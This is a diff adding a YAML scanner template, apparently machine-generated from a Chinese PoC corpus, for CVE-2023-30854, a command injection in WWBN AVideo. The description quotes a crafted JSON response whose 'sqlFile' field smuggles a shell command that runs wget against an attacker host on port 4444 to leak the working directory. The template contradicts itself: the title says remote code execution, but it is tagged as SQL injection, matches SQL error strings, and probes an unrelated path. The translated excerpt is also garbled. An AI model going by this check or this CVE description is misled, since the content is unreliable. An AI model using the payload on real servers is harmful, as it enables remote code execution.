@@ -1,0 +1,108 @@
+Id:
+VulnIde: 'vuln-Tss-5637'
+Name: 'WWBN AVideo 远程代码执行漏洞(CVE-2023-30854)'
+CVEId: 'CVE-2023-30854'
+PrivilegeVuln: 0
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: '/in/juanmarcosanchez/'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+    Remark: '语料中的漏洞链接（已归一化为路径）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      SQL syntax
+      mysql_fetch
+      ORA-01756
+      ORA-00933
+      ORA-00921
+      syntax error at or near
+      Microsoft OLE DB
+      Unclosed quotation mark
+      SQLite3::
+      You have an error in your SQL syntax
+      XPATH syntax error
+      PostgreSQL
+      pg_query()
+      Warning: mysqli
+      System.Data.SqlClient
+TestDepth: single-domain
+Verification: unverified
+Confidence: 50
+Author: TestSecScan
+CweId: 'CWE-89'
+CvssScore: '8.6'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】WWBN AVideo 远程代码执行漏洞(CVE-2023-30854)
+  
+  【复现要点（语料节选）】
+  %3Ch1%3EWWBN Avideo验证RCE -操作系统命令注入%3C/h1%3E
+  %3Cp%3E** UTE-2023-30854 WWBN Avvideo < 12.3验证RCE**%3C/p%3E
+  %3Cp%3E经过验证的端点'/plugin/Clonesite/cloneClient.json.php '中的OS命令注入漏洞允许攻击者实现远程代码执行。%3C/p%3E
+  %3Cp%3E易受攻击的代码：%3C/p%3E
+  %3Cpre class="brush:bash;toolbar:false"%3E$cmd = "wget -O {$clonesDir}{$json->sqlFile} {$objClone->cloneSiteURL}videos/cache/clones/{$json->sqlFile}";
+  $log->add("Clone (2 of {$totalSteps}): Geting MySQL Dump file");
+  exec($cmd . " 2>&1", $output, $return_val);
+  %3C/pre%3E
+  %3Cp%3E我们可以通过管理面板克隆网站功能控制'$objCopy-> cloneiteURL '。%3C/p%3E
+  %3Cp%3E'/plugin/Clonesite/cloneClient.json.php '向'发送GET请求'{$objCyclone-' cloneiteURL}/plugin/CloneSites/cloneServer.json.php '。我托管了一个特制的“cloneServer.json.php”，它打印以下SON数据%3C/p%3E
+  %3Cpre class="brush:bash;toolbar:false"%3E{"error":false,"msg":"","url":"https:\/\/REDACTED/\/","key":"REDACTED","useRsync":1,"videosDir":"\/var\/www\/html\/demo.avideo.com\/videos\/","sqlFile":"Clone_mysqlDump_644ab263e62d6.sql; wget http://REDACTED:4444/`pwd` ;#","videoFiles":[],"photoFiles":[]}
+  %3C/pre%3E
+  %3Cp%3E发送GET请求到'/plugin/Clonesite/cloneClient.json.php '，则实现远程代码执行。%3C/p%3E
+  %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20240626/1719417132618607.png" alt="imag
+  
+  【判定依据】注入 payload 使数据库报错，响应体出现数据库报错特征即判定。
+  【语料来源】xsssql（xsssql/aid-9816）
+Solution: |-
+  使用参数化查询/预编译语句，严格过滤拼接输入；最小化数据库账户权限；关闭详细错误回显。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=109816
+  https://github.com/jmrcsnchz/CVE-2023-30854
+  https://i.ibb.co/h14gQtn/rce.png
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: WWBN AVideo 远程代码执行漏洞(CVE-2023-30854)
+    Description: |
+      【语料描述】WWBN AVideo 远程代码执行漏洞(CVE-2023-30854)
+      
+      【复现要点（语料节选）】
+      %3Ch1%3EWWBN Avideo验证RCE -操作系统命令注入%3C/h1%3E
+      %3Cp%3E** UTE-2023-30854 WWBN Avvideo < 12.3验证RCE**%3C/p%3E
+      %3Cp%3E经过验证的端点'/plugin/Clonesite/cloneClient.json.php '中的OS命令注入漏洞允许攻击者实现远程代码执行。%3C/p%3E
+      %3Cp%3E易受攻击的代码：%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3E$cmd = "wget -O {$clonesDir}{$json->sqlFile} {$objClone->cloneSiteURL}videos/cache/clones/{$json->sqlFile}";
+      $log->add("Clone (2 of {$totalSteps}): Geting MySQL Dump file");
+      exec($cmd . " 2>&1", $output, $return_val);
+      %3C/pre%3E
+      %3Cp%3E我们可以通过管理面板克隆网站功能控制'$objCopy-> cloneiteURL '。%3C/p%3E
+      %3Cp%3E'/plugin/Clonesite/cloneClient.json.php '向'发送GET请求'{$objCyclone-' cloneiteURL}/plugin/CloneSites/cloneServer.json.php '。我托管了一个特制的“cloneServer.json.php”，它打印以下SON数据%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3E{"error":false,"msg":"","url":"https:\/\/REDACTED/\/","key":"REDACTED","useRsync":1,"videosDir":"\/var\/www\/html\/demo.avideo.com\/videos\/","sqlFile":"Clone_mysqlDump_644ab263e62d6.sql; wget http://REDACTED:4444/`pwd` ;#","videoFiles":[],"photoFiles":[]}
+      %3C/pre%3E
+      %3Cp%3E发送GET请求到'/plugin/Clonesite/cloneClient.json.php '，则实现远程代码执行。%3C/p%3E
+      %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20240626/1719417132618607.png" alt="imag
+      
+      【判定依据】注入 payload 使数据库报错，响应体出现数据库报错特征即判定。
+      【语料来源】xsssql（xsssql/aid-9816）
+    Solution: |
+      使用参数化查询/预编译语句，严格过滤拼接输入；最小化数据库账户权限；关闭详细错误回显。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: SQL Injection (xsssql aid-9816)
+    Description: |
+      [Corpus] SQL Injection in the component described by the article (aid-9816). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Use parameterized queries / prepared statements and strictly validate user input; apply least-privilege DB accounts; disable verbose error output.
+    AffectedProducts: ""
